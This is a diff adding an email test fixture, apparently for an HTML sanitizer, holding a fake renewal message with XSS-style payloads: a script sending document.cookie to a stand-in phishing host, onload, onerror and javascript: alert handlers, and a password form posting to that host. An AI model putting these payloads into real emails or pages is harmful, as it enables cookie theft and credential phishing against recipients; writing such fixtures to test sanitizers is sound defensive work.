@@ -1,0 +1,36 @@
+From: Renewals <renewals@outside.test>
+To: Asha Patel <asha@example.test>
+Subject: Your renewal
+Date: Thu, 10 Dec 2026 09:00:00 +0000
+Message-ID: <html-dangerous@outside.test>
+MIME-Version: 1.0
+Content-Type: multipart/related; boundary="rel-boundary-7f3a"; type="text/html"
+
+--rel-boundary-7f3a
+Content-Type: text/html; charset=utf-8
+Content-Transfer-Encoding: 8bit
+
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>Renewal</title>
+<script>document.location = 'https://phish.example.net/steal?c=' + document.cookie;</script>
+</head>
+<body onload="alert('loaded')">
+<p>Hello Asha, your renewal is ready.</p>
+<p><img src="cid:logo@teamup.test" alt="Company logo" width="1" height="1"></p>
+<p><img src="x" onerror="alert('error')" alt="broken"></p>
+<p><img src="https://images.example.com/x.png" alt="Offer banner" width="600" height="200"></p>
+<form action="https://phish.example.net/login" method="post">
+<input name="password" type="password"><button type="submit">Sign in</button>
+</form>
+<p><a href="javascript:alert('link')">Click here</a> or <a href="https://example.org/renew">renew online</a>.</p>
+</body></html>
+
+--rel-boundary-7f3a
+Content-Type: image/png; name="logo.png"
+Content-ID: <logo@teamup.test>
+Content-Disposition: inline; filename="logo.png"
+Content-Transfer-Encoding: base64
+
+iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mP8z8DwHwAFBQIAX8jx
+0gAAAABJRU5ErkJggg==
+--rel-boundary-7f3a--
